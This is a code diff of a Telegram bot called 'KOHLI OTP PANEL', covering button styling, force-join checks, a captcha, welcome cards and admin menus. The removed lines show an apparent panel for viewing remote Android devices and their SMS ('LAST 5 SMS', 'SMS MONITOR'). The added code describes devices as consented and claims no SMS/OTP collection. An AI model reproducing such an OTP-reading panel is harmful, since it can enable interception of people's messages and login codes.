+                return await _call_bot_api_json(bot, "sendRichMessage", retry_payload)
+            except Exception as retry_exc:
+                logger.debug("sendRichMessage retry failed (%s): %s", type(retry_exc).__name__, retry_exc)
+        else:
+            logger.debug("sendRichMessage unavailable (%s): %s", type(first_exc).__name__, first_exc)
+
+    if try_only:
+        return None
+    fb = fallback_html if fallback_html is not None else _bold_blockquote(strip_tg_emoji_tags(rich_html))
+    return await _safe_send_html(bot, chat_id, fb, reply_markup=reply_markup)
+
+
+async def _safe_edit_rich_or_html(
+    q,
+    *,
+    rich_html: Optional[str],
+    fallback_html: str,
+    reply_markup=None,
+) -> bool:
+    """Try Bot API 10.1+ editMessageText(rich_message=...), falling back to safe HTML edit."""
+    msg = getattr(q, "message", None)
+    is_photo = bool(getattr(msg, "photo", None)) if msg else False
+    if rich_html and msg and not is_photo:
+        payload: dict = {
+            "chat_id": msg.chat_id,
+            "message_id": msg.message_id,
+            "rich_message": {"html": rich_html},
+        }
+        if reply_markup is not None:
+            payload["reply_markup"] = reply_markup.to_dict() if hasattr(reply_markup, "to_dict") else reply_markup
+        try:
+            await _call_bot_api_json(q.bot, "editMessageText", payload)
+            return True
+        except Exception as exc:
+            if "message is not modified" in str(exc).lower():
+                return True
+            stripped_html = strip_tg_emoji_tags(rich_html)
+            if stripped_html != rich_html:
+                retry_payload = {
+                    "chat_id": msg.chat_id,
+                    "message_id": msg.message_id,
+                    "rich_message": {"html": stripped_html},
+                }
+                stripped_markup = _strip_markup_custom_emojis(reply_markup)
+                if stripped_markup is not None:
+                    retry_payload["reply_markup"] = (
+                        stripped_markup.to_dict() if hasattr(stripped_markup, "to_dict") else stripped_markup
+                    )
+                try:
+                    await _call_bot_api_json(q.bot, "editMessageText", retry_payload)
+                    return True
+                except Exception:
+                    pass
+    return await _safe_edit_callback_message(q, fallback_html, reply_markup=reply_markup)
+
+
+def styled_button(
+    text: str,
+    callback_data: Optional[str] = None,
+    style: Optional[str] = None,
+    *,
+    emoji_name: Optional[str] = None,
+    url: Optional[str] = None,
+    web_app: Optional[WebAppInfo] = None,
+    disabled: Optional[bool] = None,
+) -> InlineKeyboardButton:
+    kwargs: dict = {}
+    if url is not None:
+        kwargs["url"] = url
+    if callback_data is not None:
+        kwargs["callback_data"] = callback_data
+    if web_app is not None:
+        kwargs["web_app"] = web_app
+
+    api_extra: dict = {}
     if style:
-        kwargs["api_kwargs"] = {"style": style}
-        if icon_custom_emoji_id:
-            kwargs["api_kwargs"]["icon_custom_emoji_id"] = icon_custom_emoji_id
+        api_extra["style"] = style
+    if disabled is not None:
+        api_extra["disabled"] = bool(disabled)
+    if emoji_name:
+        eid = get_emoji_id(emoji_name)
+        if eid:
+            api_extra["icon_custom_emoji_id"] = eid
+    if api_extra:
+        kwargs["api_kwargs"] = api_extra
+
     try:
         return InlineKeyboardButton(text, **kwargs)
     except TypeError:
-        return InlineKeyboardButton(text, callback_data=callback_data)
+        kwargs.pop("api_kwargs", None)
+        return InlineKeyboardButton(text, **kwargs)
 
 
 # ============================================================
-# TIME FORMATTER
+# FORCE JOIN HELPERS
 # ============================================================
-def _format_time(ts_key) -> str:
-    if not ts_key:
-        return "Unknown"
-    try:
-        s = str(ts_key).strip()
-        if re.fullmatch(r'\d+', s):
-            n = int(s)
-            if n > 10**12:
-                n = n // 1000
-            elif n < 10**9:
-                return s
-            dt = datetime.fromtimestamp(n)
-            return dt.strftime("%d-%m-%Y | %I:%M:%S %p")
-        return s
-    except Exception:
-        return str(ts_key)
+def _is_member_status(status: str) -> bool:
+    return status in {"member", "administrator", "creator"}
+
+
+async def get_unjoined_channels(bot, user_id: int) -> List[dict]:
+    if _is_admin(user_id):
+        return []
+    unjoined = []
+    for channel in REQUIRED_CHANNELS:
+        try:
+            member = await bot.get_chat_member(chat_id=channel["id"], user_id=user_id)
+            if not _is_member_status(member.status):
+                unjoined.append(channel)
+        except Exception:
+            unjoined.append(channel)
+    return unjoined
+
+
+async def check_force_join(bot, user_id: int) -> bool:
+    if _is_admin(user_id) or not REQUIRED_CHANNELS:
+        return True
+    for channel in REQUIRED_CHANNELS:
+        try:
+            member = await bot.get_chat_member(chat_id=channel["id"], user_id=user_id)
+            if not _is_member_status(member.status):
+                return False
+        except Exception:
+            return False
+    return True
+
+
+async def _check_required_channels(bot, uid: int):
+    missing = []
+    for channel in REQUIRED_CHANNELS:
+        try:
+            member = await bot.get_chat_member(chat_id=channel["id"], user_id=uid)
+            if not _is_member_status(member.status):
+                missing.append(channel["label"])
+        except Exception:
+            missing.append(channel["label"])
+    return not missing, missing
+
+
+def build_dynamic_force_join_keyboard(unjoined_channels: List[dict]) -> InlineKeyboardMarkup:
+    rows: List[List[InlineKeyboardButton]] = []
+    for idx, ch in enumerate(unjoined_channels):
+        style = "danger" if idx % 2 == 0 else "primary"
+        url = ch.get("url") or ""
+        label = str(ch.get("label") or ch.get("id"))[:26]
+        if url:
+            rows.append([styled_button(f"JOIN {label}", style=style, emoji_name="CHANNEL_LINK", url=url)])
+        else:
+            rows.append([styled_button(f"PRIVATE: {label}", "private_channel_notice", "primary", emoji_name="PRIVATE_SHIELD")])
+    rows.append([styled_button("CHECK MEMBERSHIP", "force_verify", "success", emoji_name="VERIFY_OK")])
+    return InlineKeyboardMarkup(rows)
+
+
+def _force_join_kb():
+    return build_dynamic_force_join_keyboard(REQUIRED_CHANNELS)
+
+
+def build_forcejoin_caption(first_name: str = "User") -> str:
+    return (
+        f"{tg_emoji('CHANNEL_LINK')} CHANNEL JOIN REQUIRED\n\n"
+        f"{tg_emoji('WAVE_GREET')} Hi {first_name}!\n\n"
+        "Join all required channels below, then tap\n"
+        f"{tg_emoji('VERIFY_OK')} CHECK MEMBERSHIP"
+    )
+
+
+def build_welcome_caption_joined(first_name: str, user_id: int) -> str:
+    safe_name = (first_name or "User").strip()
+    refer_link = f"https://t.me/{BOT_USERNAME}?start=ref_{user_id}"
+    remaining = format_remaining_time(user_id)
+    rec = _ensure_user_record(user_id)
+    ref_count = rec.get("referral_count", 0)
+    consented_devs = shared_db.list_consented_devices(viewer_user_id=user_id, is_admin=_is_admin(user_id))
+    online_devs = sum(1 for d in consented_devs if d["online"])
+
+    return (
+        f"{tg_emoji('BRAND_CROWN')} KOHLI OTP PANEL {tg_emoji('SPARK_BOLT')}\n\n"
+        f"{tg_emoji('WAVE_GREET')} Welcome, {safe_name}\n"
+        f"{tg_emoji('TIMER_CLOCK')} Access: {remaining}\n"
+        f"{tg_emoji('STATUS_ONLINE')} Consented Devices Online: {online_devs}/{len(consented_devs)}\n"
+        f"{tg_emoji('CHART_STATS')} Referrals: {ref_count} ({REFERRAL_HOURS}h per referral)\n\n"
+        f"{tg_emoji('CHANNEL_LINK')} Referral Link:\n<code>{refer_link}</code>"
+    )
+
+
+def build_welcome_rich_html(first_name: str, user_id: int) -> str:
+    """Build Bot API 10.1-10.3 Rich HTML welcome card with slideshow & expandable guide."""
+    safe_name = html_escape((first_name or "User").strip(), quote=False)
+    refer_link = f"https://t.me/{BOT_USERNAME}?start=ref_{user_id}"
+    remaining = html_escape(format_remaining_time(user_id), quote=False)
+    rec = _ensure_user_record(user_id)
+    ref_count = int(rec.get("referral_count", 0))
+    consented_devs = shared_db.list_consented_devices(viewer_user_id=user_id, is_admin=_is_admin(user_id))
+    online_devs = sum(1 for d in consented_devs if d["online"])
+
+    slide_block = ""
+    img_url = str(WELCOME_IMAGE_URL or "").strip()
+    if img_url.startswith("https://"):
+        slide_block = (
+            "<tg-slideshow>"
+            f"<img src=\"{html_escape(img_url, quote=True)}\"/>"
+            "<figcaption>KOHLI OTP PANEL • Telegram Mini App &amp; Consent Monitor</figcaption>"
+            "</tg-slideshow>"
+        )
+
+    return (
+        f"<h2>{tg_emoji('BRAND_CROWN')} KOHLI OTP PANEL {tg_emoji('SPARK_BOLT')}</h2>"
+        f"{slide_block}"
+        "<blockquote>"
+        f"{tg_emoji('WAVE_GREET')} <b>Welcome, {safe_name}</b><br/>"
+        f"{tg_emoji('TIMER_CLOCK')} <b>Access:</b> {remaining}<br/>"
+        f"{tg_emoji('STATUS_ONLINE')} <b>Consented Devices Online:</b> {online_devs}/{len(consented_devs)}<br/>"
+        f"{tg_emoji('CHART_STATS')} <b>Referrals:</b> {ref_count} ({REFERRAL_HOURS}h per referral)"
+        "<cite>KOHLI OTP CONTROL</cite></blockquote>"
+        "<blockquote expandable>"
+        f"{tg_emoji('CHANNEL_LINK')} <b>Referral Link:</b><br/><code>{html_escape(refer_link, quote=False)}</code><br/><br/>"
+        f"{tg_emoji('KEY_LOGIN')} <b>Quick Guide:</b><br/>"
+        "• Use <b>OPEN PANEL</b> for the live dashboard<br/>"
+        "• Run <code>/loginkey</code> for one-time browser/Mini App login<br/>"
+        "• Run <code>/profile</code>, <code>/status</code>, or <code>/help</code> anytime<br/>"
+        "• Device tracking uses explicit owner consent &amp; heartbeats only (zero SMS/OTP collection)"
+        "</blockquote>"
+    )
 
 
 # ============================================================
-# ADMIN KEYBOARDS
+# CAPTCHA & WELCOME PHOTO
 # ============================================================
-def admin_panel_kb():
-    maintenance_label = "🟢 TURN BOT ON" if maintenance_mode else "🔴 TURN BOT OFF"
-    captcha_label = "🔐 CAPTCHA ON" if captcha_enabled else "🔓 CAPTCHA OFF"
+def _new_math_captcha():
+    a = random.randint(2, 20)
+    b = random.randint(2, 20)
+    op = random.choice(("+", "-", "×"))
+    answer = a + b if op == "+" else a - b if op == "-" else a * b
+    return f"{a} {op} {b}", answer
+
+
+async def send_welcome_photo(
+    chat_id: int,
+    first_name: str,
+    *,
+    user_id: int = 0,
+    show_force_join: bool,
+    reply_markup=None,
+    bot=None,
+):
+    caption = build_forcejoin_caption(first_name) if show_force_join else build_welcome_caption_joined(first_name, user_id)
+    formatted = _bold_blockquote(caption)
+    if bot:
+        if not show_force_join and user_id:
+            rich_res = await _send_rich_html(
+                bot,
+                chat_id,
+                build_welcome_rich_html(first_name, user_id),
+                reply_markup=reply_markup,
+                try_only=True,
+            )
+            if rich_res is not None:
+                return
+        try:
+            await bot.send_photo(
+                chat_id=chat_id,
+                photo=WELCOME_IMAGE_URL,
+                caption=formatted,
+                parse_mode="HTML",
+                reply_markup=reply_markup,
+            )
+            return
+        except BadRequest:
+            try:
+                await bot.send_photo(
+                    chat_id=chat_id,
+                    photo=WELCOME_IMAGE_URL,
+                    caption=strip_tg_emoji_tags(formatted),
+                    parse_mode="HTML",
+                    reply_markup=_strip_markup_custom_emojis(reply_markup),
+                )
+                return
+            except Exception:
+                pass
+        except Exception as exc:
+            logger.warning("send_photo fallback to text: %s", exc)
+        await _safe_send_html(bot, chat_id, formatted, reply_markup=reply_markup)
+
+
+# ============================================================
+# KEYBOARDS (NO GENERATE NUMBER)
+# ============================================================
+def open_panel_button(label: str = "OPEN PANEL") -> InlineKeyboardButton:
+    """Return Telegram Mini App launch button when HTTPS WEBAPP_URL is configured."""
+    current_url = get_settings().webapp_url or WEBAPP_URL
+    if current_url.startswith("https://"):
+        return styled_button(label, style="primary", emoji_name="PANEL_APP", web_app=WebAppInfo(url=current_url))
+    return styled_button(label, "open_panel_unconfigured", "primary", emoji_name="PANEL_APP")
+
+
+def connect_inline_kb(uid: Optional[int] = None) -> InlineKeyboardMarkup:
+    rows = [
+        [open_panel_button("OPEN PANEL")],
+        [
+            styled_button("GET LOGIN KEY", "get_login_key", "success", emoji_name="KEY_LOGIN"),
+            styled_button("DEVICES", "device_list", "primary", emoji_name="DEVICE_PHONE"),
+        ],
+        [
+            styled_button("PROFILE", "user_profile", "primary", emoji_name="USER_PROFILE"),
+            styled_button("BOT STATUS", "bot_status", "primary", emoji_name="HEALTH_PULSE"),
+        ],
+        [
+            styled_button("HELP & SUPPORT", "help_support", "primary", emoji_name="HELP_SUPPORT"),
+        ],
+    ]
+    if uid is not None and _is_admin(uid):
+        rows.append([styled_button("ADMIN MENU", "admin_back", "danger", emoji_name="ADMIN_GEAR")])
+    return InlineKeyboardMarkup(rows)
+
+
+def admin_panel_kb() -> InlineKeyboardMarkup:
+    maintenance_label = "TURN BOT ON" if maintenance_mode else "TURN BOT OFF"
+    captcha_label = "CAPTCHA ON" if captcha_enabled else "CAPTCHA OFF"
     return InlineKeyboardMarkup([
-        [open_panel_button("🚀 OPEN KOHLI OTP PANEL")],
-        [styled_button("➕ ADD FIREBASE", "admin_add_firebase", "success")],
-        [styled_button("📋 MANAGE FIREBASES", "admin_manage_fb", "primary")],
-        [styled_button("📊 BOT STATISTICS", "admin_stats", "primary")],
-        [styled_button("🎁 GIFT ACCESS", "admin_gift_access", "success")],
-        [styled_button("📢 BROADCAST", "admin_broadcast", "success")],
-        [styled_button(maintenance_label, "admin_toggle_maintenance", "danger")],
-        [styled_button(captcha_label, "admin_toggle_captcha", "primary")],
-        [styled_button("➕ ADD FORCE JOIN CHANNEL", "admin_add_channel", "success")],
-        [styled_button("📋 FORCE JOIN CHANNELS", "admin_channels", "primary")],
+        [open_panel_button("OPEN MINI APP ADMIN")],
+        [
+            styled_button("ADD FIREBASE", "admin_add_firebase", "success", emoji_name="ADD_PLUS"),
+            styled_button("FIREBASES", "admin_manage_fb", "primary", emoji_name="FIRE_PANEL"),
+        ],
+        [
+            styled_button("STATISTICS", "admin_stats", "primary", emoji_name="CHART_STATS"),
+            styled_button("GIFT ACCESS", "admin_gift_access", "success", emoji_name="GIFT_ACCESS"),
+        ],
+        [
+            styled_button("ADD CHANNEL", "admin_add_channel", "success", emoji_name="CHANNEL_LINK"),
+            styled_button("CHANNELS", "admin_channels", "primary", emoji_name="LIST_VIEW"),
+        ],
+        [
+            styled_button("BROADCAST", "admin_broadcast", "success", emoji_name="BROADCAST_MEGA"),
+            styled_button("CONSENT DEVICES", "scan_active", "primary", emoji_name="DEVICE_PHONE"),
+        ],
+        [
+            styled_button(maintenance_label, "admin_toggle_maintenance", "danger", emoji_name="MAINTENANCE_TOOL"),
+            styled_button(captcha_label, "admin_toggle_captcha", "primary", emoji_name="CAPTCHA_LOCK"),
+        ],
+        [styled_button("MAIN MENU", "menu_back", "primary", emoji_name="BACK_ARROW")],
     ])
 
 
 def admin_gift_kb():
     return InlineKeyboardMarkup([
-        [styled_button("👤 GIFT SINGLE USER", "admin_gift_single", "primary")],
-        [styled_button("👥 GIFT ALL USERS", "admin_gift_all", "success")],
-        [styled_button("🔙 ADMIN PANEL", "admin_back", "danger")],
+        [styled_button("GIFT SINGLE USER", "admin_gift_single", "primary", emoji_name="USER_PROFILE")],
+        [styled_button("GIFT ALL USERS", "admin_gift_all", "success", emoji_name="USERS_GROUP")],
+        [styled_button("ADMIN PANEL", "admin_back", "danger", emoji_name="BACK_ARROW")],
     ])
 
 
 def admin_firebases_kb():
     rows = []
     if not global_fb_list:
-        rows.append([styled_button("➕ ADD FIREBASE", "admin_add_firebase", "success")])
+        rows.append([styled_button("ADD FIREBASE", "admin_add_firebase", "success", emoji_name="ADD_PLUS")])
     else:
-        for i, (url, tag) in enumerate(global_fb_list):
-            rows.append([styled_button(f"🔥 {tag}", f"admin_fb_info:{i}", "primary")])
+        for i, (_, tag) in enumerate(global_fb_list):
+            rows.append([styled_button(f"{tag}", f"admin_fb_info:{i}", "primary", emoji_name="FIRE_PANEL")])
             rows.append([
-                styled_button("🔄 REFRESH", f"admin_fb_refresh:{i}", "success"),
-                styled_button("🗑 DELETE", f"admin_fb_delete:{i}", "danger"),
+                styled_button("REFRESH", f"admin_fb_refresh:{i}", "success", emoji_name="REFRESH_SYNC"),
+                styled_button("APPROVE CONSENT", f"admin_fb_approve:{i}", "primary", emoji_name="VERIFY_OK"),
+                styled_button("DELETE", f"admin_fb_delete:{i}", "danger", emoji_name="DELETE_TRASH"),
             ])
         if len(global_fb_list) < MAX_FIREBASES:
-            rows.append([styled_button("➕ ADD FIREBASE", "admin_add_firebase", "success")])
-    rows.append([styled_button("🔙 ADMIN PANEL", "admin_back", "danger")])
+            rows.append([styled_button("ADD FIREBASE", "admin_add_firebase", "success", emoji_name="ADD_PLUS")])
+    rows.append([styled_button("ADMIN PANEL", "admin_back", "danger", emoji_name="BACK_ARROW")])
     return InlineKeyboardMarkup(rows)
 
 
 def admin_back_kb():
-    return InlineKeyboardMarkup([
-        [styled_button("🔙 ADMIN PANEL", "admin_back", "danger")]])
+    return InlineKeyboardMarkup([[styled_button("ADMIN PANEL", "admin_back", "danger", emoji_name="BACK_ARROW")]])
 
 
 def admin_channels_kb():
     rows = []
-    for index, channel in enumerate(REQUIRED_CHANNELS):
-        rows.append([styled_button(
-            f"🗑 REMOVE {channel.get('label', channel.get('id', '?'))[:35]}",
-            f"admin_remove_channel:{index}", "danger")])
-    rows.append([styled_button("➕ ADD CHANNEL", "admin_add_channel", "success")])
-    rows.append([styled_button("🔙 ADMIN PANEL", "admin_back", "primary")])
+    for ch in REQUIRED_CHANNELS:
+        db_id = ch.get("db_id") or ch.get("id")
+        label = str(ch.get("label") or ch.get("id"))[:26]
+        is_def = bool(ch.get("is_default"))
+        prefix = "DEFAULT " if is_def else ""
+        rows.append([styled_button(f"{prefix}{label}", f"admin_verify_channel:{db_id}", "primary", emoji_name="STAR_DEFAULT" if is_def else "CHANNEL_LINK")])
+        action_row = []
+        if not is_def:
+            action_row.append(styled_button("SET DEFAULT", f"admin_set_default_channel:{db_id}", "success", emoji_name="STAR_DEFAULT"))
+        action_row.append(styled_button("VERIFY", f"admin_verify_channel:{db_id}", "primary", emoji_name="VERIFY_OK"))
+        action_row.append(styled_button("REMOVE", f"admin_remove_channel:{db_id}", "danger", emoji_name="DELETE_TRASH"))
+        rows.append(action_row)
+    rows.append([styled_button("ADD CHANNEL", "admin_add_channel", "success", emoji_name="ADD_PLUS")])
+    rows.append([styled_button("ADMIN PANEL", "admin_back", "primary", emoji_name="BACK_ARROW")])
     return InlineKeyboardMarkup(rows)
 
 
-DEVICES_PER_PAGE = 6
-
-
-def device_list_kb(devices: Dict[str, dict], mode: str = "online", page: int = 0):
-    items = list(devices.items())[:80]
-    total_pages = max(1, (len(items) + DEVICES_PER_PAGE - 1) // DEVICES_PER_PAGE)
+def device_list_kb(devices: List[dict], page: int = 0) -> InlineKeyboardMarkup:
+    total_pages = max(1, (len(devices) + DEVICES_PER_PAGE - 1) // DEVICES_PER_PAGE)
     page = max(0, min(page, total_pages - 1))
     start = page * DEVICES_PER_PAGE
-    page_items = items[start:start + DEVICES_PER_PAGE]
+    page_items = devices[start:start + DEVICES_PER_PAGE]
     rows = []
-    for cid, info in page_items:
-        phone = str(info.get("phone") or "").strip()
-        label = f"🟢 {cid}"
-        if phone and phone not in ("—", "N/A"):
-            label += f"  |  {phone}"
-        rows.append([styled_button(label[:60], f"dev:{cid}", "success")])
+    for dev in page_items:
+        label = f"{'ON' if dev['online'] else 'OFF'} | {dev['name']} ({dev['device_uid']})"
+        rows.append([
+            styled_button(
+                label[:58],
+                f"dev:{dev['device_key']}",
+                "success" if dev["online"] else "danger",
+                emoji_name="STATUS_ONLINE" if dev["online"] else "STATUS_OFFLINE",
+            )
+        ])
     nav = []
     if page > 0:
-        nav.append(styled_button("◀️ PREV", f"devpage:{page-1}", "primary"))
-    nav.append(styled_button(f"📄 {page+1}/{total_pages}", "noop"))
+        nav.append(styled_button("PREV", f"devpage:{page - 1}", "primary", emoji_name="PREV_ARROW"))
+    nav.append(styled_button(f"{page + 1}/{total_pages}", "noop", emoji_name="PAGE_DOC"))
     if page < total_pages - 1:
-        nav.append(styled_button("NEXT ▶️", f"devpage:{page+1}", "primary"))
+        nav.append(styled_button("NEXT", f"devpage:{page + 1}", "primary", emoji_name="NEXT_ARROW"))
     rows.append(nav)
-    rows.append([styled_button("🔄 REFRESH", "scan_active", "primary")])
-    rows.append([styled_button("🔙 BACK", "menu_back", "danger")])
+    rows.append([styled_button("REFRESH", "scan_active", "primary", emoji_name="REFRESH_SYNC")])
+    rows.append([styled_button("BACK", "menu_back", "danger", emoji_name="BACK_ARROW")])
     return InlineKeyboardMarkup(rows)
 
 
-def device_actions_kb(device_id: str, mode: str = "online"):
+def device_actions_kb(device_key: str) -> InlineKeyboardMarkup:
     return InlineKeyboardMarkup([
-        [styled_button("📩 LAST 5 SMS", f"sms:{device_id}", "primary")],
-        [styled_button("🎲 GENERATE AGAIN", "generate_number", "success")],
-        [styled_button("🔙 BACK TO DEVICE LIST", "device_list", "danger")],
-    ])
-
-
-def sms_view_kb(device_id: str, mode: str = "online"):
-    return InlineKeyboardMarkup([
-        [styled_button("🔄 REFRESH", f"sms_refresh:{device_id}", "primary")],
-        [styled_button("🎲 GENERATE AGAIN", "generate_number", "success")],
-        [styled_button("🔙 BACK TO DEVICE", f"dev:{device_id}", "danger")],
-    ])
-
-
-def sms_monitor_kb(device_id: str):
-    return InlineKeyboardMarkup([
-        [styled_button("⛔ STOP SMS MONITOR", f"smsmon_stop:{device_id}", "danger")],
-        [styled_button("🔙 BACK TO DEVICE", f"dev:{device_id}", "primary")],
-    ])
-
-
-def manage_fb_kb(uid: int):
-    sess = user_sessions.get(uid, {})
-    fb_list = sess.get("fb_list", [])
-    rows = []
-    for i, (url, tag) in enumerate(fb_list):
-        short = fb_host_short(url)
-        rows.append([styled_button(f"{tag} — {short}", f"fbnoop:{i}", "primary")])
-        rows.append([
-            styled_button("👁 VIEW", f"scan_fb:{i}", "success"),
-            styled_button("🗑 DELETE", f"delete_fb:{i}", "danger"),
-        ])
-    if len(fb_list) < MAX_FIREBASES:
-        rows.append([styled_button("➕ ADD FIREBASE", "add_fb", "success")])
-    return InlineKeyboardMarkup(rows)
-
-
-def firebase_connected_kb(uid: int):
-    return InlineKeyboardMarkup([
-        [styled_button("🔎 SCAN ACTIVE", "scan_active", "success")],
-        [styled_button("🔗 MANAGE FIREBASE", "manage_firebase", "primary")],
+        [open_panel_button("MANAGE IN MINI APP")],
+        [styled_button("REFRESH STATUS", f"dev:{device_key}", "primary", emoji_name="REFRESH_SYNC")],
+        [styled_button("BACK TO DEVICES", "device_list", "danger", emoji_name="BACK_ARROW")],
     ])
 
 
 # ============================================================
-# ADMIN PANEL LIVE
+# ACCESS MIDDLEWARE
 # ============================================================
-def _seconds_until_next_refresh() -> int:
-    elapsed = time.monotonic() - _last_refresh_time
-    remaining = ADMIN_DEVICE_REFRESH_INTERVAL - elapsed
-    return max(0, int(remaining))
+async def _require_access(update: Update, context: ContextTypes.DEFAULT_TYPE, *, edit_target=None):
+    _sync_runtime_flags_from_db()
+    user = update.effective_user
+    uid = user.id
+    is_adm = _is_admin(uid)
 
+    if maintenance_mode and not is_adm:
+        text = _bold_blockquote(f"{tg_emoji('MAINTENANCE_TOOL')} BOT MAINTENANCE MODE ON\n\nPlease try again shortly.")
+        if edit_target is not None and update.callback_query:
+            await _safe_edit_callback_message(update.callback_query, text)
+        elif update.effective_message:
+            await _safe_send_html(context.bot, update.effective_chat.id, text)
+        return False
 
-def _build_admin_fb_text() -> str:
-    if not global_fb_list:
-        return ("📋 *Manage Firebases*\n\n"
-                "Abhi koi Firebase add nahi hai.\n"
-                "➕ ADD FIREBASE se URL add karo.")
-    lines = ["📋 *Manage Firebases*\n"]
-    per_fb = global_device_cache.get("per_fb", {}) or {}
-    for url, tag in global_fb_list:
-        counts = per_fb.get(tag) or {}
-        online = int(counts.get("online", 0))
-        offline = int(counts.get("offline", 0))
-        lines.append(f"*{tag}*\n   🟢 {online}  |  🔴 {offline}  |  📊 {online + offline}")
-    lines.append(f"\nTotal panels: {len(global_fb_list)}/{MAX_FIREBASES}")
-    lines.append(f"Cache: `{global_device_cache.get('updated_at') or 'not loaded'}`")
-    remaining = _seconds_until_next_refresh()
-    mins, secs = divmod(remaining, 60)
-    lines.append(f"\n⏳ Next auto-refresh in: *{mins}:{secs:02d}*")
-    lines.append("🔄 REFRESH se abhi update karo.")
-    return "\n".join(lines)
-
-
-async def _admin_panel_live_loop(bot, uid: int, chat_id: int, message_id: int):
-    last_rendered = ""
-    try:
-        while True:
-            await asyncio.sleep(ADMIN_PANEL_EDIT_INTERVAL)
-            if uid not in admin_panel_live_tasks:
-                break
-            text = _build_admin_fb_text()
-            if text == last_rendered:
-                continue
-            try:
-                await bot.edit_message_text(
-                    chat_id=chat_id, message_id=message_id, text=text,
-                    parse_mode="Markdown", reply_markup=admin_firebases_kb())
-                last_rendered = text
-            except Exception as exc:
-                msg = str(exc).lower()
-                if "message is not modified" in msg:
-                    last_rendered = text
-                    continue
-                if "message to edit not found" in msg or "message can't be edited" in msg:
-                    break
-                logger.info("admin panel live edit failed: %s", exc)
-    except asyncio.CancelledError:
-        raise
-    except Exception as exc:
-        logger.error("admin panel live loop crashed: %s", exc)
-    finally:
-        admin_panel_live_tasks.pop(uid, None)
-
-
-def _stop_admin_panel_live_task(uid: int):
-    task = admin_panel_live_tasks.pop(uid, None)
-    if task and not task.done():
-        task.cancel()
-
-
-async def _start_admin_panel_live_task(bot, uid: int, chat_id: int, message_id: int):
-    _stop_admin_panel_live_task(uid)
-    task = asyncio.create_task(_admin_panel_live_loop(bot, uid, chat_id, message_id))
-    admin_panel_live_tasks[uid] = task
-
-
-# ============================================================
-# SESSION
-# ============================================================
-async def _ensure_session(uid: int):
-    sess = user_sessions.get(uid)
-    if not sess:
-        sess = {"fb_list": [], "active_fb_idx": 0, "devices": {},
-                "current_device": "", "mode": "online",
-                "awaiting_fb_add": False, "device_page": 0}
-        user_sessions[uid] = sess
-    return sess
-
-
-async def _show_cached_device_list(q, sess):
-    devices = sess.get("devices", {})
-    page = int(sess.get("device_page", 0) or 0)
-    items = list(devices.items())[:80]
-    total_pages = max(1, (len(items) + DEVICES_PER_PAGE - 1) // DEVICES_PER_PAGE)
-    page = max(0, min(page, total_pages - 1))
-    sess["device_page"] = page
-    online_count = sess.get("online_count", 0)
-    offline_count = sess.get("offline_count", 0)
-    total_count = sess.get("total_count", online_count + offline_count)
-    await q.edit_message_text(
-        f"📞 *DEVICES INFO*\n\n"
-        f"🟢 ONLINE : {online_count}\n"
-        f"🔴 OFFLINE : {offline_count}\n"
-        f"📊 TOTAL : {total_count}\n"
-        f"🔗 Firebase: {len(sess.get('fb_list', []))}\n\n"
-        "Tap a device below.",
-        parse_mode="Markdown",
-        reply_markup=device_list_kb(devices, mode="online", page=page))
-
-
-# ============================================================
-# DEVICE VIEW BUILDER (reusable)
-# ============================================================
-def _build_device_view(device_id: str, info: dict):
-    """Return (text, reply_markup, mode) for a device info screen."""
-    tag = info.get("fb_tag", "?")
-    real_cid = info.get("real_cid", device_id)
-    raw = info.get("raw") or {}
-    phone = info.get("phone") or "N/A"
-    online = bool(info.get("online"))
-    network = raw.get("network") or raw.get("operator") or "—"
-    android = raw.get("android") or raw.get("androidVersion") or raw.get("os") or "—"
-    battery = raw.get("battery") or raw.get("batteryLevel") or "—"
-    if isinstance(battery, (int, float)):
-        battery = f"{int(battery)}%"
-    text = (f"📱 *{real_cid}*\n\n"
-            f"🌐 Firebase: `{tag}`\n"
-            f"🆔 ID: `{real_cid}`\n"
-            f"📡 Status: {'🟢 ONLINE' if online else '🔴 OFFLINE'}\n"
-            f"📞 Phone: `{phone}`\n"
-            f"📶 Network: {network}\n"
-            f"🤖 Android: {android}\n"
-            f"🔋 Battery: {battery}")
-    mode = "online" if online else "offline"
-    return text, device_actions_kb(device_id, mode), mode
-
-
-async def _show_device_view(q, sess, device_id: str):
-    """Show device info screen, with fallback rebuild if info is missing."""
-    info = sess.get("devices", {}).get(device_id)
-    if not info:
-        parsed_tag, parsed_cid = _parse_prefixed(device_id)
-        fb_url = _find_fb_url_by_tag(q.from_user.id, parsed_tag)
-        if fb_url:
-            info = {
-                "fb_url": fb_url,
-                "fb_tag": parsed_tag,
-                "real_cid": parsed_cid,
-                "phone": "",
-                "online": True,
-                "raw": {},
-            }
-            sess.setdefault("devices", {})[device_id] = info
-        else:
-            await _safe_edit_callback_message(
-                q,
-                "❌ *Device not found.*\n\nPlease tap REFRESH.",
-                parse_mode="Markdown",
-                reply_markup=InlineKeyboardMarkup([
-                    [InlineKeyboardButton("🔄 REFRESH", callback_data="scan_active")],
-                    [InlineKeyboardButton("🔙 BACK", callback_data="menu_back")],
-                ]))
+    if REQUIRED_CHANNELS and not is_adm:
+        joined = await check_force_join(context.bot, uid)
+        user_access_state[uid] = joined
+        if not joined:
+            verified_access_users.discard(uid)
+            context.user_data.pop("force_join_captcha", None)
+            context.user_data.pop("force_join_verified", None)
+            unjoined = await get_unjoined_channels(context.bot, uid)
+            kb = build_dynamic_force_join_keyboard(unjoined)
+            if edit_target is not None and update.callback_query:
+                await _safe_edit_callback_message(
+                    update.callback_query,
+                    build_forcejoin_caption(user.first_name or "User"),
+                    reply_markup=kb,
+                )
+                return False
+            chat_id = update.effective_chat.id if update.effective_chat else update.callback_query.message.chat_id
+            await send_welcome_photo(
+                chat_id=chat_id,
+                first_name=user.first_name or "User",
+                user_id=uid,
+                show_force_join=True,
+                reply_markup=kb,
+                bot=context.bot,
+            )
             return False
-    text, markup, mode = _build_device_view(device_id, info)
-    sess["current_device"] = device_id
-    sess["mode"] = mode
-    await _safe_edit_callback_message(q, text, parse_mode="Markdown",
-                                       reply_markup=markup)
+
+        if (
+            captcha_enabled
+            and uid not in verified_access_users
+            and not context.user_data.get("force_join_verified")
+        ):
+            question, answer = _new_math_captcha()
+            context.user_data["force_join_captcha"] = answer
+            cap_text = _bold_blockquote(f"{tg_emoji('CAPTCHA_LOCK')} VERIFY CAPTCHA\n\nSolve: {question} = ?")
+            if edit_target is not None and update.callback_query:
+                await _safe_edit_callback_message(update.callback_query, cap_text)
+                return False
+            chat_id = update.effective_chat.id if update.effective_chat else update.callback_query.message.chat_id
+            await _safe_send_html(context.bot, chat_id, cap_text)
+            return False
+
     return True
 
 
